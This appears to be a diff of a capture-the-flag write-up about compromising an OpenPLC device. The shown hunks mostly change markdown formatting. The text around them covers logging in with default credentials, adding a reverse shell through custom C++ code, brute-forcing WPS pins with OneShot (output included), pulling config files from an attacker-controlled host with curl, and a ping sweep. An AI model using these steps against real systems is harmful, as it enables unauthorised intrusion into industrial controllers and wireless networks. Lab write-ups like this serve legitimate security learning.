@@ -14,7 +14,7 @@ After trying some XSS, turns out the creds are just default (openplc, openplc)
 
 On the hardware panel we can add our own C++ code to the PLC. I'll overwrite initCustomLayer() and add a simple reverse shell:
 
-```
+```cpp
 #include <iostream>
 #include <cstdlib>
 
@@ -25,9 +25,15 @@ void initCustomLayer()
 ```
 
 Upgrade shell:
-`python3 -c 'import pty; pty.spawn("/bin/bash")'`
 
-`iw wlan0 scan`
+```sh
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+```
+
+```sh
+iw wlan0 scan
+```
+
 ```
 BSS 02:00:00:00:01:00(on wlan0)
         last seen: 6049.900s [boottime]
@@ -69,15 +75,19 @@ BSS 02:00:00:00:01:00(on wlan0)
 ```
 
 # WPS Attack
-It's running WPS, read this article: https://firewalltimes.com/wps-attacks/
+
+It's running WPS, read this article: [https://firewalltimes.com/wps-attacks/](https://firewalltimes.com/wps-attacks/)
 
 Researched into "Pixie Attack", a way to brute force WPS pins.
 Tried Reaver, couldn't get it to run with it's dependencies decided to look for another one.
-Found a repo here: https://github.com/kimocoder/OneShot
+Found a repo here: [https://github.com/kimocoder/OneShot](https://github.com/kimocoder/OneShot)
 
 Move pixiewps and OneShot into a folder, zip and curl onto the victim.
 
-`python3 oneshot.py -i wlan0 -K`
+```sh
+python3 oneshot.py -i wlan0 -K
+```
+
 ```
 python3 oneshot.py -i wlan0 -K
 [*] Running wpa_supplicant…
@@ -116,10 +126,9 @@ Select target (press Enter to refresh): 1
 [+]
 ```
 
-Connect to the WiFi
-https://wiki.somlabs.com/index.php/Connecting_to_WiFi_network_using_systemd_and_wpa-supplicant
+Connect to the WiFi: [https://wiki.somlabs.com/index.php/Connecting_to_WiFi_network_using_systemd_and_wpa-supplicant](https://wiki.somlabs.com/index.php/Connecting_to_WiFi_network_using_systemd_and_wpa-supplicant)
 
-```
+```sh
 curl http://10.10.15.64:8000/wifinetictwo/wpa_supplicant.conf >> /etc/wpa_supplicant/wpa_supplicant-wlan0.conf
 curl http://10.10.15.64:8000/wifinetictwo/25-wlan.network >> /etc/systemd/network/25-wlan.network
 systemctl enable wpa_supplicant@wlan0.service
@@ -127,8 +136,11 @@ systemctl restart systemd-networkd.service
 systemctl restart wpa_supplicant@wlan0.service
 ```
 
-Ping sweep
-`for i in {1..254} ;do (ping -c 1 10.0.3.$i | grep "bytes from" &) ;done`
+Ping sweep:
+
+```sh
+for i in {1..254} ;do (ping -c 1 10.0.3.$i | grep "bytes from" &) ;done
+```
 
 ```
 64 bytes from 10.0.3.1: icmp_seq=1 ttl=64 time=0.055 ms
